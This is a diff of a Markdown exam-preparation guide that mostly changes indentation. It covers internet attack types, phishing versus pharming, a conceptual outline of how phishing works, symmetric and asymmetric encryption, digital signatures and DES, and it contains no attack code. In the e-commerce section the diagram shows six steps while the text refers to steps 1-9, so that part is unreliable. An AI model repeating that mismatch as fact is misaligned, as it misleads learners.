-    - Zero-day exploit — attacks a vulnerability before any patch exists.
+   - Phishing — impersonating a trusted party by email or SMS to steal credentials.
+   - Malware — virus, worm, trojan or spyware installed to damage or spy on a system.
+   - Ransomware — encrypts the victim's files and demands payment for the key.
+   - DoS / DDoS — floods a service so legitimate users cannot reach it.
+   - Man-in-the-Middle (MITM) — intercepts and possibly alters communication between two parties.
+   - SQL Injection — inserts malicious SQL into an input field to read or destroy a database.
+   - Cross-Site Scripting (XSS) — injects script into a web page that runs in other users' browsers.
+   - Password attack — brute force, dictionary attack or credential stuffing to guess or reuse passwords.
+   - DNS spoofing / pharming — poisons DNS so a correctly typed address leads to a fake site.
+   - Zero-day exploit — attacks a vulnerability before any patch exists.
 
-    Others worth naming
-    - Session hijacking, ARP spoofing, drive-by download, cryptojacking, supply chain attack, social engineering, insider threat, and botnet recruitment.
+   Others worth naming
+   - Session hijacking, ARP spoofing, drive-by download, cryptojacking, supply chain attack, social engineering, insider threat, and botnet recruitment.
 
 10. **Write down the name of different attack through internet.** *[Combined Bank (HBFC and BKB) Assistant Programmer 2018 compact it 1162 (ET: N/A)]*, *[Bangladesh Development Bank Senior Officer (IT) 2017 compact it 1219 (ET: N/A)]*
 
 Answer: Internet attacks are easiest to learn when grouped by **what the attacker targets** — the person, the machine, the network, the application, or the credentials.
 
-    1. Social engineering attacks — the target is the **person**
-    - **Phishing** — a mass fake email or SMS leading to a fake login page.
-    - **Spear phishing** — the same, but researched and aimed at one named individual.
-    - **Whaling** — spear phishing aimed at a senior executive.
-    - **Smishing** (by SMS) and **vishing** (by phone call).
-    - **Pretexting** — inventing a believable story ("I am from IT support") to extract information.
-    - **Baiting** — leaving an infected USB drive where a curious person will find it.
-    - **Business email compromise** — impersonating a director to order a fraudulent payment.
+   1. Social engineering attacks — the target is the **person**
+   - **Phishing** — a mass fake email or SMS leading to a fake login page.
+   - **Spear phishing** — the same, but researched and aimed at one named individual.
+   - **Whaling** — spear phishing aimed at a senior executive.
+   - **Smishing** (by SMS) and **vishing** (by phone call).
+   - **Pretexting** — inventing a believable story ("I am from IT support") to extract information.
+   - **Baiting** — leaving an infected USB drive where a curious person will find it.
+   - **Business email compromise** — impersonating a director to order a fraudulent payment.
 
-    2. Malware attacks — the target is the **machine**
-    - **Virus** (attaches to a file), **worm** (spreads by itself over the network), **trojan horse** (disguised as useful software).
-    - **Ransomware** — encrypts the victim's data and demands payment.
-    - **Spyware**, **adware**, **keylogger** — silent observation and theft.
-    - **Rootkit** — hides deep in the OS so the infection cannot be seen.
-    - **Botnet** — the machine is quietly enrolled in an attacker's army.
-    - **Cryptojacking** — the machine's CPU is stolen to mine cryptocurrency.
+   2. Malware attacks — the target is the **machine**
+   - **Virus** (attaches to a file), **worm** (spreads by itself over the network), **trojan horse** (disguised as useful software).
+   - **Ransomware** — encrypts the victim's data and demands payment.
+   - **Spyware**, **adware**, **keylogger** — silent observation and theft.
+   - **Rootkit** — hides deep in the OS so the infection cannot be seen.
+   - **Botnet** — the machine is quietly enrolled in an attacker's army.
+   - **Cryptojacking** — the machine's CPU is stolen to mine cryptocurrency.
 
-    3. Network attacks — the target is the **traffic**
-    - **DoS** and **DDoS** — flood the service until real users cannot reach it.
-    - **Man-in-the-Middle** — sit between two parties and read or alter everything.
-    - **ARP spoofing**, **DNS spoofing / cache poisoning**, **IP spoofing**, **MAC flooding**.
-    - **Packet sniffing** — read unencrypted traffic off the wire.
-    - **Session hijacking** — steal the session cookie and become the logged-in user.
-    - **DHCP starvation** and the **rogue DHCP server** that follows it.
-    - **Evil twin / rogue access point** — a fake Wi-Fi hotspot.
+   3. Network attacks — the target is the **traffic**
+   - **DoS** and **DDoS** — flood the service until real users cannot reach it.
+   - **Man-in-the-Middle** — sit between two parties and read or alter everything.
+   - **ARP spoofing**, **DNS spoofing / cache poisoning**, **IP spoofing**, **MAC flooding**.
+   - **Packet sniffing** — read unencrypted traffic off the wire.
+   - **Session hijacking** — steal the session cookie and become the logged-in user.
+   - **DHCP starvation** and the **rogue DHCP server** that follows it.
+   - **Evil twin / rogue access point** — a fake Wi-Fi hotspot.
 
-    4. Web application attacks — the target is the **application**
-    - **SQL injection** — inject SQL through an input field and read or change the database.
-    - **Cross-Site Scripting (XSS)** — inject JavaScript that runs in another user's browser.
-    - **Cross-Site Request Forgery (CSRF)** — make a logged-in user's browser send an action they never intended.
-    - **Directory traversal**, **file inclusion**, **command injection**, **insecure file upload**.
-    - **Clickjacking** — hide a real button under a decoy.
+   4. Web application attacks — the target is the **application**
+   - **SQL injection** — inject SQL through an input field and read or change the database.
+   - **Cross-Site Scripting (XSS)** — inject JavaScript that runs in another user's browser.
+   - **Cross-Site Request Forgery (CSRF)** — make a logged-in user's browser send an action they never intended.
+   - **Directory traversal**, **file inclusion**, **command injection**, **insecure file upload**.
+   - **Clickjacking** — hide a real button under a decoy.
 
-    5. Password and access attacks — the target is the **credential**
-    - **Brute force** (try everything), **dictionary attack** (try likely words), **rainbow table** (reverse unsalted hashes).
-    - **Credential stuffing** — reuse username/password pairs leaked from another site.
-    - **Privilege escalation** — turn a normal account into an administrator.
+   5. Password and access attacks — the target is the **credential**
+   - **Brute force** (try everything), **dictionary attack** (try likely words), **rainbow table** (reverse unsalted hashes).
+   - **Credential stuffing** — reuse username/password pairs leaked from another site.
+   - **Privilege escalation** — turn a normal account into an administrator.
 
-    6. Advanced and other
-    - **Zero-day exploit** — uses a flaw the vendor does not yet know about, so no patch exists.
-    - **Supply chain attack** — compromise a trusted vendor or library to reach its customers.
-    - **Advanced Persistent Threat (APT)** — a long, quiet, well-funded intrusion.
-    - **Insider threat**, **drive-by download**, **buffer overflow**.
+   6. Advanced and other
+   - **Zero-day exploit** — uses a flaw the vendor does not yet know about, so no patch exists.
+   - **Supply chain attack** — compromise a trusted vendor or library to reach its customers.
+   - **Advanced Persistent Threat (APT)** — a long, quiet, well-funded intrusion.
+   - **Insider threat**, **drive-by download**, **buffer overflow**.
 
-    Points to note
-    - The pattern behind the list: technical defences have improved a great deal, so attackers increasingly go after the **two weakest links — people and misconfiguration.**
-    - If the question asks for only a few, give one from each group with a one-line explanation. Naming ten attacks without explaining any scores less than naming four and explaining them.
+   Points to note
+   - The pattern behind the list: technical defences have improved a great deal, so attackers increasingly go after the **two weakest links — people and misconfiguration.**
+   - If the question asks for only a few, give one from each group with a one-line explanation. Naming ten attacks without explaining any scores less than naming four and explaining them.
 
    Both attacks at once
    ![Man-in-the-middle: the attacker relays traffic between two parties while reading or modifying it](images/mitm-attack-gfg.jpg)
@@ -1190,26 +1190,26 @@ Answer:
 
 Answer: Both send the victim to a fake website to steal credentials, but they differ in HOW the victim gets there.
 
-    | Point | Phishing | Pharming |
-    |---|---|---|
-    | Method | Tricks the user into clicking a malicious link | Redirects the user even when they type the correct address |
-    | User action required | Yes — the victim must click something | No — the victim does nothing wrong |
-    | Attack vector | Email, SMS, phone call, social media | DNS cache poisoning, compromised DNS server, altered hosts file |
-    | Scale | One message reaches one inbox at a time | One poisoned DNS server redirects thousands of users at once |
-    | URL in the address bar | Usually a slightly wrong domain, which a careful user may spot | The CORRECT domain, so nothing looks suspicious |
-    | Detection by the user | Possible, by checking the link and sender | Almost impossible without checking the certificate |
-    | Primary defence | Awareness, email filtering, MFA | DNSSEC, secure DNS, HTTPS certificate validation |
-    | Danger level | Lower — depends on the user falling for it | Higher — the user cannot detect it by care alone |
+   | Point | Phishing | Pharming |
+   |---|---|---|
+   | Method | Tricks the user into clicking a malicious link | Redirects the user even when they type the correct address |
+   | User action required | Yes — the victim must click something | No — the victim does nothing wrong |
+   | Attack vector | Email, SMS, phone call, social media | DNS cache poisoning, compromised DNS server, altered hosts file |
+   | Scale | One message reaches one inbox at a time | One poisoned DNS server redirects thousands of users at once |
+   | URL in the address bar | Usually a slightly wrong domain, which a careful user may spot | The CORRECT domain, so nothing looks suspicious |
+   | Detection by the user | Possible, by checking the link and sender | Almost impossible without checking the certificate |
+   | Primary defence | Awareness, email filtering, MFA | DNSSEC, secure DNS, HTTPS certificate validation |
+   | Danger level | Lower — depends on the user falling for it | Higher — the user cannot detect it by care alone |
 
-    Examples
+   Examples
 
-    Phishing
-    - An email arrives appearing to come from a bank: "Your account will be suspended within 24 hours. Click here to verify." The link points to `www.dutch-bang1a.com` (with a digit "1" replacing the "l"). A careful user would notice the wrong domain.
+   Phishing
+   - An email arrives appearing to come from a bank: "Your account will be suspended within 24 hours. Click here to verify." The link points to `www.dutch-bang1a.com` (with a digit "1" replacing the "l"). A careful user would notice the wrong domain.
 
-    Pharming
-    - The DNS resolver used by an office is poisoned. An employee correctly types `www.dutchbanglabank.com` in the browser, and the address bar shows exactly that — but the DNS answer points to the attacker's server, so a perfect replica of the login page appears. Nothing in the URL looks wrong.
+   Pharming
+   - The DNS resolver used by an office is poisoned. An employee correctly types `www.dutchbanglabank.com` in the browser, and the address bar shows exactly that — but the DNS answer points to the attacker's server, so a perfect replica of the login page appears. Nothing in the URL looks wrong.
 
-    - Common defence for both: always check for HTTPS and a valid certificate. A pharming site cannot produce a certificate that a browser will accept for the real domain, so a certificate warning is the last line of defence.
+   - Common defence for both: always check for HTTPS and a valid certificate. A pharming site cannot produce a certificate that a browser will accept for the real domain, so a certificate warning is the last line of defence.
 
    Phishing beside pharming
    ![A phishing attack using a fraudulent message to lure the victim to a fake site](images/phishing-gfg.webp)
@@ -1220,32 +1220,32 @@ Answer: Both send the victim to a fake website to steal credentials, but they di
 
 Answer:
 
-    (a) How a phishing attack is carried out
-    - Step 1 — Preparation. The attacker registers a look-alike domain and builds a pixel-perfect copy of a real login page.
-    - Step 2 — Bait. A message is sent by email, SMS or social media, impersonating a bank, employer or service provider, and creating urgency: "Your account will be blocked", "You have won a prize", "Verify immediately".
-    - Step 3 — Hook. The victim clicks the link and reaches the fake page, or opens an attachment carrying malware.
-    - Step 4 — Harvest. The victim enters username, password, card number or OTP, which goes straight to the attacker.
-    - Step 5 — Exploit. The attacker logs into the real account, transfers money, or uses the credentials elsewhere because people reuse passwords.
-    - Often the fake page then redirects to the genuine site, so the victim suspects nothing.
+   (a) How a phishing attack is carried out
+   - Step 1 — Preparation. The attacker registers a look-alike domain and builds a pixel-perfect copy of a real login page.
+   - Step 2 — Bait. A message is sent by email, SMS or social media, impersonating a bank, employer or service provider, and creating urgency: "Your account will be blocked", "You have won a prize", "Verify immediately".
+   - Step 3 — Hook. The victim clicks the link and reaches the fake page, or opens an attachment carrying malware.
+   - Step 4 — Harvest. The victim enters username, password, card number or OTP, which goes straight to the attacker.
+   - Step 5 — Exploit. The attacker logs into the real account, transfers money, or uses the credentials elsewhere because people reuse passwords.
+   - Often the fake page then redirects to the genuine site, so the victim suspects nothing.
 
-    (b) Damage it can cause
+   (b) Damage it can cause
 
-    To an individual
-    - Direct financial loss from unauthorised transfers and card use.
-    - Identity theft — loans and accounts opened in the victim's name.
-    - Loss of personal data, photographs and private messages, sometimes leading to blackmail.
-    - Account takeover of email, which then unlocks every other account through password reset.
+   To an individual
+   - Direct financial loss from unauthorised transfers and card use.
+   - Identity theft — loans and accounts opened in the victim's name.
+   - Loss of personal data, photographs and private messages, sometimes leading to blackmail.
+   - Account takeover of email, which then unlocks every other account through password reset.
 
-    To an organisation
-    - Large financial fraud, especially through Business Email Compromise where a finance officer is tricked into paying a fake invoice.
-    - Data breach of customer records, with regulatory penalties.
-    - Ransomware entry — most ransomware infections begin with a phishing email.
-    - Reputational damage and loss of customer trust.
-    - Operational disruption and incident response cost.
-    - Legal liability under data protection rules.
+   To an organisation
+   - Large financial fraud, especially through Business Email Compromise where a finance officer is tricked into paying a fake invoice.
+   - Data breach of customer records, with regulatory penalties.
+   - Ransomware entry — most ransomware infections begin with a phishing email.
+   - Reputational damage and loss of customer trust.
+   - Operational disruption and incident response cost.
+   - Legal liability under data protection rules.
 
-    Prevention
-    - Multi-factor authentication, staff awareness training with simulated phishing, email filtering with SPF/DKIM/DMARC, verifying any payment request through a second channel, and never sharing an OTP or PIN with anyone.
+   Prevention
+   - Multi-factor authentication, staff awareness training with simulated phishing, email filtering with SPF/DKIM/DMARC, verifying any payment request through a second channel, and never sharing an OTP or PIN with anyone.
 
    Sitting in the middle
    ![A man-in-the-middle attack, where the attacker intercepts and may alter the traffic passing between two parties who believe they are talking directly to each other](images/mitm-attack-gfg.jpg)
@@ -1505,45 +1505,45 @@ Answer: Operationally, encryption is designed to be UNDONE and hashing is design
 
 Answer:
 
-    (a) Symmetric vs Asymmetric
+   (a) Symmetric vs Asymmetric
 
-    | Point | Symmetric | Asymmetric |
-    |---|---|---|
-    | Keys | ONE shared secret key | A PAIR — public and private |
-    | Encrypt / decrypt | Same key for both | Public encrypts, private decrypts |
-    | Speed | Very fast | 100-1000 times slower |
-    | Key distribution | Difficult — the secret must be shared safely | Easy — the public key is published |
-    | Number of keys for n users | `n(n−1)/2` | `2n` |
-    | Key length for equivalent security | 128-256 bits | 2048-4096 bits (RSA) |
-    | Digital signature support | No | Yes |
-    | Best for | Bulk data encryption | Key exchange, signatures, small data |
-    | Examples | AES, DES, 3DES, Blowfish, RC4 | RSA, ECC, Diffie-Hellman, DSA, ElGamal |
+   | Point | Symmetric | Asymmetric |
+   |---|---|---|
+   | Keys | ONE shared secret key | A PAIR — public and private |
+   | Encrypt / decrypt | Same key for both | Public encrypts, private decrypts |
+   | Speed | Very fast | 100-1000 times slower |
+   | Key distribution | Difficult — the secret must be shared safely | Easy — the public key is published |
+   | Number of keys for n users | `n(n−1)/2` | `2n` |
+   | Key length for equivalent security | 128-256 bits | 2048-4096 bits (RSA) |
+   | Digital signature support | No | Yes |
+   | Best for | Bulk data encryption | Key exchange, signatures, small data |
+   | Examples | AES, DES, 3DES, Blowfish, RC4 | RSA, ECC, Diffie-Hellman, DSA, ElGamal |
 
-    (b) Example algorithms
-    - Symmetric: AES (128/192/256-bit, the current standard), DES (56-bit, broken), 3DES (deprecated), Blowfish, Twofish, ChaCha20.
-    - Hash (no key): SHA-256, SHA-512, MD5, bcrypt, Argon2.
+   (b) Example algorithms
+   - Symmetric: AES (128/192/256-bit, the current standard), DES (56-bit, broken), 3DES (deprecated), Blowfish, Twofish, ChaCha20.
+   - Hash (no key): SHA-256, SHA-512, MD5, bcrypt, Argon2.
 
-    (c) Types of cipher
+   (c) Types of cipher
 
-    By technique
-    - Substitution cipher — each element is replaced by another. Caesar, Vigenère, monoalphabetic.
-    - Transposition cipher — elements are rearranged, not replaced. Rail fence, columnar transposition.
-    - Product cipher — combines both, which is what modern block ciphers do.
+   By technique
+   - Substitution cipher — each element is replaced by another. Caesar, Vigenère, monoalphabetic.
+   - Transposition cipher — elements are rearranged, not replaced. Rail fence, columnar transposition.
+   - Product cipher — combines both, which is what modern block ciphers do.
 
-    By unit of operation
-    - Block cipher — encrypts fixed-size blocks (AES: 128-bit blocks). Modes: ECB, CBC, CTR, GCM.
-    - Stream cipher — encrypts one bit or byte at a time (RC4, ChaCha20). Faster, used where data arrives continuously.
+   By unit of operation
+   - Block cipher — encrypts fixed-size blocks (AES: 128-bit blocks). Modes: ECB, CBC, CTR, GCM.
+   - Stream cipher — encrypts one bit or byte at a time (RC4, ChaCha20). Faster, used where data arrives continuously.
 
-    Classical vs modern
-    - Classical ciphers (Caesar, Playfair, Hill, Vigenère) are all broken by frequency analysis; modern ones (AES, RSA, ECC) rely on computational hardness instead.
+   Classical vs modern
+   - Classical ciphers (Caesar, Playfair, Hill, Vigenère) are all broken by frequency analysis; modern ones (AES, RSA, ECC) rely on computational hardness instead.
 
-    (d) Factors affecting cryptographic strength
-    - Key length — the most important factor; each extra bit doubles brute-force effort (AES-128 needs 2¹²⁸ attempts).
-    - Algorithm strength, randomness & implementation quality — use a peer-reviewed standard algorithm with keys/IVs from a cryptographically secure random source (an IV must never repeat with the same key), resistant to side-channel, differential/linear cryptanalysis and birthday attacks.
-    - Key management — generation, storage, rotation, destruction; most real breaches come from stolen keys, not broken maths.
-    - Mode of operation — ECB leaks patterns and must be avoided; GCM gives confidentiality and integrity together.
-    - Password hashing — salting plus a slow function (bcrypt, Argon2) to resist brute force.
-    - Future-proofing — quantum resistance, since Shor's algorithm threatens RSA and ECC.
+   (d) Factors affecting cryptographic strength
+   - Key length — the most important factor; each extra bit doubles brute-force effort (AES-128 needs 2¹²⁸ attempts).
+   - Algorithm strength, randomness & implementation quality — use a peer-reviewed standard algorithm with keys/IVs from a cryptographically secure random source (an IV must never repeat with the same key), resistant to side-channel, differential/linear cryptanalysis and birthday attacks.
+   - Key management — generation, storage, rotation, destruction; most real breaches come from stolen keys, not broken maths.
+   - Mode of operation — ECB leaks patterns and must be avoided; GCM gives confidentiality and integrity together.
+   - Password hashing — salting plus a slow function (bcrypt, Argon2) to resist brute force.
+   - Future-proofing — quantum resistance, since Shor's algorithm threatens RSA and ECC.
 
    The two key systems
    ![Symmetric key encryption using one shared secret key for both encryption and decryption, beside asymmetric encryption using a public key to encrypt and a matching private key to decrypt](images/symmetric-vs-asymmetric-gfg.webp)
@@ -1554,20 +1554,20 @@ Answer:
 
 Answer:
 
-    | Point | Symmetric key encryption | Asymmetric key encryption |
-    |---|---|---|
-    | Number of keys | One shared secret key | Two — a public and a private key |
-    | Key for encryption | The shared key | Receiver's public key |
-    | Key for decryption | The same shared key | Receiver's private key |
-    | Speed | Very fast | Much slower |
-    | Key distribution | The hard problem — the key must reach the other party securely | Solved — the public key is published openly |
-    | Keys needed for n users | `n(n−1)/2` | `2n` |
-    | Typical key size | 128-256 bits | 2048-4096 bits (RSA) |
-    | Digital signature | Not supported | Supported |
-    | Suitable for | Encrypting large volumes of data | Key exchange, signatures, small messages |
-    | Algorithms | AES, DES, 3DES, Blowfish, RC4 | RSA, ECC, Diffie-Hellman, DSA |
+   | Point | Symmetric key encryption | Asymmetric key encryption |
+   |---|---|---|
+   | Number of keys | One shared secret key | Two — a public and a private key |
+   | Key for encryption | The shared key | Receiver's public key |
+   | Key for decryption | The same shared key | Receiver's private key |
+   | Speed | Very fast | Much slower |
+   | Key distribution | The hard problem — the key must reach the other party securely | Solved — the public key is published openly |
+   | Keys needed for n users | `n(n−1)/2` | `2n` |
+   | Typical key size | 128-256 bits | 2048-4096 bits (RSA) |
+   | Digital signature | Not supported | Supported |
+   | Suitable for | Encrypting large volumes of data | Key exchange, signatures, small messages |
+   | Algorithms | AES, DES, 3DES, Blowfish, RC4 | RSA, ECC, Diffie-Hellman, DSA |
 
-    - Practical reality: neither is used alone. Real systems such as TLS, PGP and SSH use hybrid encryption — asymmetric to establish a shared session key, then symmetric to encrypt the traffic.
+   - Practical reality: neither is used alone. Real systems such as TLS, PGP and SSH use hybrid encryption — asymmetric to establish a shared session key, then symmetric to encrypt the traffic.
 
    The comparison
    ![Symmetric key encryption and asymmetric key encryption shown side by side with their key usage](images/symmetric-vs-asymmetric-gfg.webp)
@@ -1578,50 +1578,50 @@ Answer:
 
 Answer:
 
-    (a) Cryptography
-    - The science of securing information by transforming it so that only the intended recipient can understand it. It provides confidentiality, integrity, authentication and non-repudiation.
+   (a) Cryptography
+   - The science of securing information by transforming it so that only the intended recipient can understand it. It provides confidentiality, integrity, authentication and non-repudiation.
 
-    (b) Symmetric vs asymmetric
+   (b) Symmetric vs asymmetric
 
-    | Point | Symmetric | Asymmetric |
-    |---|---|---|
-    | Key | One shared secret | Public + private pair |
-    | Speed | Fast | Slow |
-    | Key distribution | Hard | Easy |
-    | Use | Bulk data | Key exchange, signatures |
-    | Examples | AES, DES, 3DES | RSA, ECC, Diffie-Hellman |
+   | Point | Symmetric | Asymmetric |
+   |---|---|---|
+   | Key | One shared secret | Public + private pair |
+   | Speed | Fast | Slow |
+   | Key distribution | Hard | Easy |
+   | Use | Bulk data | Key exchange, signatures |
+   | Examples | AES, DES, 3DES | RSA, ECC, Diffie-Hellman |
 
-    - Example: a ZIP password protects a file symmetrically; HTTPS uses RSA asymmetrically to agree an AES session key.
+   - Example: a ZIP password protects a file symmetrically; HTTPS uses RSA asymmetrically to agree an AES session key.
 
-    (c) Public key encryption combined with a hash function — the digital signature
+   (c) Public key encryption combined with a hash function — the digital signature
 
-    ![Creating and verifying a digital signature: the message is hashed to a digest, the digest is encrypted with the sender's private key to form the signature, and the receiver verifies it by decrypting with the sender's public key and comparing with a freshly computed hash](images/digital-signature-gfg.webp)
+   ![Creating and verifying a digital signature: the message is hashed to a digest, the digest is encrypted with the sender's private key to form the signature, and the receiver verifies it by decrypting with the sender's public key and comparing with a freshly computed hash](images/digital-signature-gfg.webp)
 
-    *Note the reversal: encryption uses the **receiver's** keys, a signature uses the **sender's** keys. That is what makes a signature prove who sent the message. (Diagram: GeeksforGeeks, "Digital Signatures and Certificates".)*
+   *Note the reversal: encryption uses the **receiver's** keys, a signature uses the **sender's** keys. That is what makes a signature prove who sent the message. (Diagram: GeeksforGeeks, "Digital Signatures and Certificates".)*
 
-    - Hashing gives integrity, and encrypting the hash with the private key gives authentication and non-repudiation. Together they form the digital signature.
+   - Hashing gives integrity, and encrypting the hash with the private key gives authentication and non-repudiation. Together they form the digital signature.
 
-    (d) E-commerce online transaction flow
+   (d) E-commerce online transaction flow
 
-    ```
-    1. Customer -- order + card details over HTTPS --> Merchant site
-    2. Merchant -- payment request (tokenised) ------> Payment Gateway
-    3. Gateway  -- authorisation request ------------> Issuing Bank
-    4. Bank     -- approve / decline ----------------> Gateway
-    5. Gateway  -- result ---------------------------> Merchant
-    6. Merchant -- confirmation page ----------------> Customer
+   ```
+   1. Customer -- order + card details over HTTPS --> Merchant site
+   2. Merchant -- payment request (tokenised) ------> Payment Gateway
+   3. Gateway  -- authorisation request ------------> Issuing Bank
+   4. Bank     -- approve / decline ----------------> Gateway
+   5. Gateway  -- result ---------------------------> Merchant
+   6. Merchant -- confirmation page ----------------> Customer
 
-    Where each kind of cryptography is used:
-      Steps 1-5 : TLS protects every link (asymmetric for the handshake,
-                  symmetric AES for the data)
-      Step 2    : the merchant never stores the raw card number - it holds a
-                  TOKEN, so a breach of the merchant leaks nothing usable
-      Steps 3-4 : the bank's response is digitally SIGNED, so the gateway can
-                  prove it really came from the bank and was not altered
-    ```
+   Where each kind of cryptography is used:
+     Steps 1-5 : TLS protects every link (asymmetric for the handshake,
+                 symmetric AES for the data)
+     Step 2    : the merchant never stores the raw card number - it holds a
+                 TOKEN, so a breach of the merchant leaks nothing usable
+     Steps 3-4 : the bank's response is digitally SIGNED, so the gateway can
+                 prove it really came from the bank and was not altered
+   ```
 
-    - Steps 1-8 are authorisation and complete in seconds. Step 9, settlement, is the actual movement of funds and happens later in a batch.
-    - Security at each stage: TLS encrypts the channel, the card number is tokenised so the merchant never stores it, an OTP or 3-D Secure provides second-factor authentication, and the whole chain must be PCI DSS compliant.
+   - Steps 1-8 are authorisation and complete in seconds. Step 9, settlement, is the actual movement of funds and happens later in a batch.
+   - Security at each stage: TLS encrypts the channel, the card number is tokenised so the merchant never stores it, an OTP or 3-D Secure provides second-factor authentication, and the whole chain must be PCI DSS compliant.
 
 11. **Breifly Explain Asymmetric encryption.** *[WZPGCL Assistant Engineer (CSE) 27.05.2023 compact it 501 (ET: N/A)]*
 
@@ -1655,33 +1655,33 @@ Answer: Asymmetric encryption, also called public key cryptography, uses a MATHE
 
 Answer:
 
-    Symmetric encryption
-    - Uses ONE shared secret key for both encryption and decryption. Both parties must already have the same key.
-    - Fast and efficient, so it is used for bulk data.
-    - Examples: AES, DES, 3DES, Blowfish.
+   Symmetric encryption
+   - Uses ONE shared secret key for both encryption and decryption. Both parties must already have the same key.
+   - Fast and efficient, so it is used for bulk data.
+   - Examples: AES, DES, 3DES, Blowfish.
 
-    Example
-    - Alice and Bob agree on the secret key `K = 7` in advance.
-    - Alice encrypts `HELLO` by shifting each letter 7 places → `OLSSV`, and sends it.
-    - Bob decrypts by shifting back 7 → `HELLO`.
-    - Problem: how did they agree on `K = 7` safely in the first place? This is the key distribution problem.
+   Example
+   - Alice and Bob agree on the secret key `K = 7` in advance.
+   - Alice encrypts `HELLO` by shifting each letter 7 places → `OLSSV`, and sends it.
+   - Bob decrypts by shifting back 7 → `HELLO`.
+   - Problem: how did they agree on `K = 7` safely in the first place? This is the key distribution problem.
 
-    Asymmetric encryption
-    - Uses a PAIR of mathematically linked keys — a public key that is published, and a private key kept secret.
-    - What one key encrypts, only the other can decrypt.
-    - Slow, so it is used for small data and key exchange.
-    - Examples: RSA, ECC, Diffie-Hellman.
+   Asymmetric encryption
+   - Uses a PAIR of mathematically linked keys — a public key that is published, and a private key kept secret.
+   - What one key encrypts, only the other can decrypt.
+   - Slow, so it is used for small data and key exchange.
+   - Examples: RSA, ECC, Diffie-Hellman.
 
-    Example
-    - Bob publishes his public key openly. He keeps his private key secret.
-    - Alice encrypts her message with Bob's public key and sends it.
-    - Only Bob's private key can decrypt it — not even Alice can decrypt it once sent.
-    - No secret had to be shared beforehand, which solves the key distribution problem.
+   Example
+   - Bob publishes his public key openly. He keeps his private key secret.
+   - Alice encrypts her message with Bob's public key and sends it.
+   - Only Bob's private key can decrypt it — not even Alice can decrypt it once sent.
+   - No secret had to be shared beforehand, which solves the key distribution problem.
 
-    How they work together in practice — HTTPS
-    - The browser and server use asymmetric encryption (RSA or ECDH) to agree on a random session key.
-    - Then all page data is encrypted with symmetric AES using that session key.
-    - This gives the key-distribution advantage of asymmetric encryption with the speed of symmetric encryption.
+   How they work together in practice — HTTPS
+   - The browser and server use asymmetric encryption (RSA or ECDH) to agree on a random session key.
+   - Then all page data is encrypted with symmetric AES using that session key.
+   - This gives the key-distribution advantage of asymmetric encryption with the speed of symmetric encryption.
 
    One key or two
    ![Symmetric encryption with a single shared key, contrasted with asymmetric encryption using a public and private key pair](images/symmetric-vs-asymmetric-gfg.webp)
@@ -1692,28 +1692,28 @@ Answer:
 
 Answer: DES (Data Encryption Standard) is a symmetric block cipher adopted in 1977. It encrypts 64-bit blocks with a 56-bit effective key (64 bits including 8 parity bits) through 16 rounds of a Feistel network.
 
-    High-level method
-    ![The DES block cipher: a 64-bit plaintext block passes through an initial permutation, is split into two 32-bit halves, goes through 16 Feistel rounds each using a 48-bit subkey, the halves are swapped, and a final inverse permutation produces the 64-bit ciphertext](images/des-overview-gfg.webp)
+   High-level method
+   ![The DES block cipher: a 64-bit plaintext block passes through an initial permutation, is split into two 32-bit halves, goes through 16 Feistel rounds each using a 48-bit subkey, the halves are swapped, and a final inverse permutation produces the 64-bit ciphertext](images/des-overview-gfg.webp)
 
-    *DES is a Feistel cipher, which is why encryption and decryption use the same hardware — decryption is the identical process with the 16 subkeys applied in reverse order. (Diagram: GeeksforGeeks, "Data Encryption Standard (DES)".)*
+   *DES is a Feistel cipher, which is why encryption and decryption use the same hardware — decryption is the identical process with the 16 subkeys applied in reverse order. (Diagram: GeeksforGeeks, "Data Encryption Standard (DES)".)*
 
-    - Step 1 — Initial Permutation (IP). The 64 input bits are rearranged in a fixed pattern.
-    - Step 2 — Split. The block is divided into a left half `L0` and right half `R0`, 32 bits each.
-    - Step 3 — 16 rounds. In each round `i`:
-      - `Lᵢ = Rᵢ₋₁`
-      - `Rᵢ = Lᵢ₋₁ ⊕ F(Rᵢ₋₁, Kᵢ)`
-      - The function `F` expands the 32-bit half to 48 bits, XORs it with the 48-bit round subkey, passes it through eight S-boxes (which provide the non-linearity and are the heart of DES security), and then applies a P-box permutation.
-    - Step 4 — Key schedule. The 56-bit key produces 16 different 48-bit subkeys through permuted choice and left circular shifts.
-    - Step 5 — Final swap and inverse permutation produce the ciphertext.
+   - Step 1 — Initial Permutation (IP). The 64 input bits are rearranged in a fixed pattern.
+   - Step 2 — Split. The block is divided into a left half `L0` and right half `R0`, 32 bits each.
+   - Step 3 — 16 rounds. In each round `i`:
+     - `Lᵢ = Rᵢ₋₁`
+     - `Rᵢ = Lᵢ₋₁ ⊕ F(Rᵢ₋₁, Kᵢ)`
+     - The function `F` expands the 32-bit half to 48 bits, XORs it with the 48-bit round subkey, passes it through eight S-boxes (which provide the non-linearity and are the heart of DES security), and then applies a P-box permutation.
+   - Step 4 — Key schedule. The 56-bit key produces 16 different 48-bit subkeys through permuted choice and left circular shifts.
+   - Step 5 — Final swap and inverse permutation produce the ciphertext.
 
-    Properties
-    - Decryption uses the SAME algorithm with the subkeys applied in reverse order — a property of Feistel structures that halves the hardware needed.
-    - It achieves confusion (through S-boxes) and diffusion (through permutation and the Feistel structure).
+   Properties
+   - Decryption uses the SAME algorithm with the subkeys applied in reverse order — a property of Feistel structures that halves the hardware needed.
+   - It achieves confusion (through S-boxes) and diffusion (through permutation and the Feistel structure).
 
-    Why DES is obsolete
-    - A 56-bit key gives only `2⁵⁶` possibilities, brute-forced in under a day since 1998.
-    - 3DES applied DES three times for a 112-bit effective key, but is slow and now also deprecated.
-    - AES replaced it in 2001, with 128-bit blocks and 128/192/256-bit keys.
+   Why DES is obsolete
+   - A 56-bit key gives only `2⁵⁶` possibilities, brute-forced in under a day since 1998.
+   - 3DES applied DES three times for a 112-bit effective key, but is slow and now also deprecated.
+   - AES replaced it in 2001, with 128-bit blocks and 128/192/256-bit keys.
 
 14. **Identify the type of algorithm? (i) MD5 (ii) AES (iii) RSA (iv) Diffie-Hellman** *[BAPEX Assistant General Manager (ICT) 20.01.2023 compact it 461 (ET: BUET)]*
 
@@ -1726,7 +1726,7 @@ Answer: DES (Data Encryption Standard) is a symmetric block cipher adopted in 19
 | **(iii) RSA** | **Asymmetric** encryption **and** digital signature | Rivest, Shamir, Adleman, 1977. Security rests on the difficulty of **factoring** the product of two very large primes. Typical key size 2048 or 4096 bits |
